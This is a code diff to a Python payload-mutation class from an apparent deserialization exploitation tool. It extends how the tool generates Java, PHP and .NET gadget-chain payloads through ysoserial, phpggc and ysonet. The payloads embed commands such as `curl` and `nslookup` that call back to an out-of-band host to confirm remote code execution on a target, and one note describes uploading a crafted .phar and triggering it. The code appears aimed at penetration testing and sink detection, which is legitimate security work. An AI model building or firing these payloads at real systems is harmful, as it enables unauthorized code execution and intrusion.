@@ -72,7 +72,14 @@ class PayloadMutation:
 
     def mutate(self) -> Mutations:
         if self.probe == "ysoserial":
-            return self._mutate_java()
+            # 2026-12-01 (user: option A): a gadget keyword matched -> keep the in-band chains AND add
+            # the same OOB canaries the Unknown-Gadget branch gets (URLDNS + the keyword's own chains
+            # x nslookup/curl). Before, this branch sent only `whoami`: no token, so a blind sink could
+            # never be confirmed, while weaker Unknown-Gadget vectors could.
+            inband = self._mutate_java()
+            if any("error" in m for m in inband):   # no jar / no java: report it once
+                return inband
+            return inband + self._mutate_java_urldns() + self._mutate_java_rce_escalation()
         if self.probe == "urldns_probe":
             return self._mutate_java_urldns() + self._mutate_java_rce_escalation()
         if self.probe in ("gadget_chain", "magic_method"):
@@ -108,7 +115,14 @@ class PayloadMutation:
         for key, chains in self.JAVA_CHAIN_MAP.items():
             if key.lower() in self.etype.lower():
                 return chains
-        return ["CommonsCollections6", "CommonsCollections1", "Spring1"]
+        # Fallback when no gadget keyword matched ("Unknown Gadget", the common Java-native case).
+        # CommonsBeanutils1 (2026-12-01): for plain (unencrypted) ObjectInputStream sinks whose
+        # classpath has commons-beanutils but not commons-collections, which the CC chains need.
+        # (Famous from Apache Shiro, but Shiro's rememberMe is AES-encrypted — without the key this
+        # tool can't deliver to it.) Only this Unknown-Gadget fallback carries it; a captured blob
+        # naming beanutils classes is labelled "CommonsCollections Gadget" upstream (keyword
+        # "org.apache.commons") and takes JAVA_CHAIN_MAP's CC group instead — kept as is (user).
+        return ["CommonsCollections6", "CommonsCollections1", "Spring1", "CommonsBeanutils1"]
 
     def _get_java_flags(self) -> list[str]:
         try:
@@ -253,10 +267,13 @@ class PayloadMutation:
                 b64 = self._run_ysoserial(chain, command)
                 if b64:
                     payload = self._make_payload("java_rce_escalation", chain, command, b64)
+                    origin = ("gadget keyword matched — OOB canary on that chain"
+                              if self.probe == "ysoserial" else
+                              "unconfirmed Java deserialization, no specific gadget keyword matched")
                     payload["note"] = (
-                        f"Escalated from unconfirmed Java deserialization (no specific gadget keyword "
-                        f"matched) — check {oob_domain}'s interaction log for an inbound DNS/HTTP "
-                        "callback to confirm this gadget chain actually executed on the target"
+                        f"Escalated from {origin} — check {oob_domain}'s interaction log for an "
+                        "inbound DNS/HTTP callback to confirm this gadget chain actually executed "
+                        "on the target"
                     )
                     results.append(payload)
 
@@ -546,11 +563,13 @@ class PayloadMutation:
                 "hint":  f"Place phpggc at: {self.PHPGGC_PATH}"
             }] 
         for chain in chains:
-            for ptype in self.PHP_TYPE:
+            for ptype in self._phpggc_functions(chain, self.PHP_TYPE):
                 for cmd in self.PHP_TEST_COMMANDS:
                     result = self._run_phpggc(chain, ptype, cmd)
                     if result:
-                        results.append(self._make_payload("php_object", chain, cmd, result))
+                        payload = self._make_payload("php_object", chain, cmd, result)
+                        payload["function"] = ptype   # shown in the report's attempt header (None = "RCE: Command" chain)
+                        results.append(payload)
                         print(f"[+] Generated: {chain}")
 
         if not results:
@@ -570,34 +589,65 @@ class PayloadMutation:
     # done for each vector. Caches only the raw base64 string, never the _make_payload dict.
     # Lives in process memory only: one CLI run, or the whole lifetime of `serve` (restart it
     # after swapping the phpggc folder). Target responses / OOB hits are never cached.
-    _PHPGGC_OK: dict[tuple[str, str, str], str] = {}   # (chain, function, command) -> payload
-    _PHPGGC_REJECTED: set[tuple[str, str]] = set()     # (chain, function) phpggc refused
+    _PHPGGC_OK: dict[tuple[str, str, str], str] = {}   # (chain, function|"", command) -> payload
+    _PHPGGC_REJECTED: set[tuple[str, str]] = set()     # (chain, function|"") phpggc refused
+    _PHPGGC_FORM: dict[str, str] = {}                  # chain -> "command" | "function" (from `phpggc -i`)
 
     @classmethod
     def clear_phpggc_cache(cls) -> None:
         cls._PHPGGC_OK.clear()
         cls._PHPGGC_REJECTED.clear()
+        cls._PHPGGC_FORM.clear()
 
-    def _run_phpggc(self, chain: str,type:str, command: str) -> str | None:
+    def _phpggc_arg_form(self, chain: str) -> str:
+        """How phpggc wants the chain's arguments, read from `phpggc -i <chain>` ("Type : RCE: …"):
+        "command" for type "RCE: Command" (`phpggc <chain> <command>`, e.g. Symfony/RCE1, which
+        executes through proc_open), else "function" — the `<chain> <function> <command>` form the
+        tool always used (type "RCE: Function Call"; other types are still refused by phpggc, as
+        before). Cached per process; a failed lookup is not cached and falls back to "function"."""
+        form = self._PHPGGC_FORM.get(chain)
+        if form:
+            return form
+        try:
+            info = subprocess.run(["php", self.PHPGGC_PATH, "-i", chain], capture_output=True, timeout=15)
+            m = re.search(r"^Type\s*:\s*(.+)$", info.stdout.decode("utf-8", "replace"), re.M)
+        except (subprocess.SubprocessError, OSError):
+            return "function"
+        if not m:
+            return "function"
+        form = "command" if m.group(1).strip().lower().startswith("rce: command") else "function"
+        self._PHPGGC_FORM[chain] = form
+        return form
+
+    def _phpggc_functions(self, chain: str, functions) -> tuple:
+        """The function argument(s) to build `chain` with: (None,) for an "RCE: Command" chain (it
+        takes the command alone, so one payload per command), else each of `functions`."""
+        return (None,) if self._phpggc_arg_form(chain) == "command" else tuple(functions)
+
+    def _phpggc_args(self, chain: str, type: str | None, command: str) -> list[str]:
+        return [chain, command] if type is None else [chain, type, command]
+
+    def _run_phpggc(self, chain: str, type: str | None, command: str) -> str | None:
         # A rejection is keyed WITHOUT the command: phpggc refuses a (chain, function) pair for its
-        # argument shape, not the command text — e.g. Symfony/RCE1 is type "RCE: Command" and takes
-        # only <command>, so `<chain> <function> <command>` fails for whoami and curl alike. Keying
-        # on the command would retry it for every OOB token.
-        if (chain, type) in self._PHPGGC_REJECTED:
+        # argument shape, not the command text — e.g. an "RCE: PHP Code" chain given
+        # `<chain> <function> <command>` fails for whoami and curl alike. Keying on the command
+        # would retry it for every OOB token. type=None = "RCE: Command" form (`<chain> <command>`).
+        key_type = type or ""
+        if (chain, key_type) in self._PHPGGC_REJECTED:
             return None
-        cached = self._PHPGGC_OK.get((chain, type, command))
+        cached = self._PHPGGC_OK.get((chain, key_type, command))
         if cached is not None:
             return cached
         try:
-            cmd   = ["php"]  + [self.PHPGGC_PATH, chain,type, command,"-b"]
+            cmd   = ["php", self.PHPGGC_PATH] + self._phpggc_args(chain, type, command) + ["-b"]
             result = subprocess.run(cmd, capture_output=True, timeout=15)
 
             if result.returncode == 0 and result.stdout:
                 payload = result.stdout.decode().strip()
-                self._PHPGGC_OK[(chain, type, command)] = payload
+                self._PHPGGC_OK[(chain, key_type, command)] = payload
                 return payload
             if result.returncode != 0:
-                self._PHPGGC_REJECTED.add((chain, type))
+                self._PHPGGC_REJECTED.add((chain, key_type))
             # Timeouts / missing php (handled below) are NOT cached: possibly transient.
             return None
         except subprocess.TimeoutExpired:
@@ -631,10 +681,11 @@ class PayloadMutation:
         cmd = f"curl {url}"
         results: Mutations = []
         for chain in self.__resolve_php_chain():
-            for ptype in self.PHP_OOB_TYPES:
+            for ptype in self._phpggc_functions(chain, self.PHP_OOB_TYPES):
                 result = self._run_phpggc(chain, ptype, cmd)
                 if result:
                     payload = self._make_payload("php_object_oob", chain, cmd, result)
+                    payload["function"] = ptype
                     payload["note"] = (
                         f"Blind OOB canary — when unserialize() fires this POP chain the target runs "
                         f"`{cmd}`; check the collector log for this vector's token to confirm the sink "
@@ -1401,6 +1452,12 @@ class PayloadMutation:
         "TextFormattingRunProperties",    # BOTH BinaryFormatter and Json.Net; ships Microsoft.PowerShell.Editor.dll
     ]
 
+    # OOB exec canaries = DOTNET_GADGETS minus ActivitySurrogateSelector (bug K, 2026-11-24; fixed
+    # 2026-12-01): its ysonet catalog input is "None" in all 3 variants — it ignores -c and runs the
+    # bundled ExploitClass, so `curl/nslookup <token>` never reaches the target and the attempt is a
+    # wasted request. (It stays in DOTNET_GADGETS for the in-band branch — see note.md.)
+    DOTNET_OOB_EXEC_GADGETS = [g for g in DOTNET_GADGETS if g != "ActivitySurrogateSelector"]
+
     DOTNET_FORMATTER_MAP = {
         "binaryformatter": "BinaryFormatter",
         "objectstateformatter": "ObjectStateFormatter",
@@ -1547,7 +1604,7 @@ class PayloadMutation:
                 results.extend(self._dotnet_jsonnet_oob_payload(url, command))
 
         if os.path.exists(self.YSONET_PATH):
-            for gadget in self.DOTNET_GADGETS:
+            for gadget in self.DOTNET_OOB_EXEC_GADGETS:
                 for command in commands:
                     kind = "dns" if command.startswith("nslookup") else "http"
                     b64 = self._run_ysonet(formatter, gadget, command)
@@ -1558,6 +1615,46 @@ class PayloadMutation:
                             "log for an inbound callback on this vector's token to confirm the gadget executed on the target."
                         )
                         results.append(payload)
+            results.extend(self._dotnet_lookup_oob_payloads(formatter, oob_domain))
+        return results
+
+    # Lookup-only .NET canaries (2026-12-01) — the .NET counterpart of Java's URLDNS: deserializing
+    # them makes the target RESOLVE (and try to reach) the token host without creating any process,
+    # so they still confirm a sink where the exec canaries stay silent (process creation blocked by
+    # AppLocker / an IIS sandbox, no curl.exe on Server 2012/2016). From the ysonet catalog
+    # (2026-12-01 compatibility matrix, note.md): both are "Built in", Kind "Network", and both were
+    # verified to call out on a real .NET Framework 4.8.1 sink (note.md 2026-12-01):
+    #   ObjRef                   — .NET Remoting URL (tcp://host:port/uri, the form ysoserial.net
+    #                              documents). BF/Los only.
+    #   WbemClassObjectUnmarshal — bare host; native CoUnmarshalInterface resolves it and calls RPC
+    #                              :135, unauthenticated. BF/Json.NET/Los/NDCS.
+    # FileSystemInfo (UNC path with a '~' short-name component) was tried and REMOVED (user,
+    # 2026-12-01): no callout on .NET Framework 4.8.1 (BF or Json.NET), and its SMB leg can send the
+    # target account's NTLM credentials to the host in the path — not acceptable for detection.
+    # ysonet refuses an unsupported formatter (rc 127) -> _run_ysonet returns None -> skipped.
+    # Both need the token in a DNS name, so they're skipped for a path-form OOB address
+    # ('host:9000/<token>'), same rule as the nslookup canary (_oob_dns_host).
+    DOTNET_LOOKUP_GADGETS = (
+        ("ObjRef", "tcp://{host}:8080/oob"),
+        ("WbemClassObjectUnmarshal", "{host}"),
+    )
+
+    def _dotnet_lookup_oob_payloads(self, formatter: str, oob_domain: str) -> Mutations:
+        host = self._oob_dns_host(oob_domain)
+        if not host:
+            return []
+        results: Mutations = []
+        for gadget, template in self.DOTNET_LOOKUP_GADGETS:
+            target = template.format(host=host)
+            b64 = self._run_ysonet(formatter, gadget, target)
+            if b64:
+                payload = self._make_payload("dotnet_lookup_oob", f"{formatter}/{gadget}: dns lookup", target, b64)
+                payload["note"] = (
+                    f"Blind OOB lookup canary via ysonet {gadget} — on deserialization the target resolves "
+                    f"{host} (no process is created); a DNS hit on this vector's token confirms the sink "
+                    "deserialized the payload. It proves deserialization, not code execution."
+                )
+                results.append(payload)
         return results
 
     def _dotnet_jsonnet_oob_payload(self, url: str, command: str = "") -> Mutations:
@@ -1632,11 +1729,11 @@ class PayloadMutation:
             }]
 
         for chain in list(chains)[:3]:
-            for ptype in self.PHP_TYPE:
+            for ptype in self._phpggc_functions(chain, self.PHP_TYPE):
                 for cmd in self.TEST_COMMANDS:
                     try:
                         proc = subprocess.run(
-                            ["php", self.PHPGGC_PATH, chain, ptype, cmd, "-p", "phar", "-o", "-"],
+                            ["php", self.PHPGGC_PATH] + self._phpggc_args(chain, ptype, cmd) + ["-p", "phar", "-o", "-"],
                             capture_output=True, timeout=15,
                         )
                     except (subprocess.SubprocessError, OSError, UnicodeDecodeError):
@@ -1647,6 +1744,7 @@ class PayloadMutation:
 
                     b64 = base64.b64encode(proc.stdout).decode()
                     payload = self._make_payload("wrapper_phar", chain, cmd, b64)
+                    payload["function"] = ptype
                     payload["note"] = (
                         "Upload this .phar to the target (e.g. via avatar/file upload), then trigger "
                         "deserialization by referencing phar://<uploaded_path>/test.txt in a "
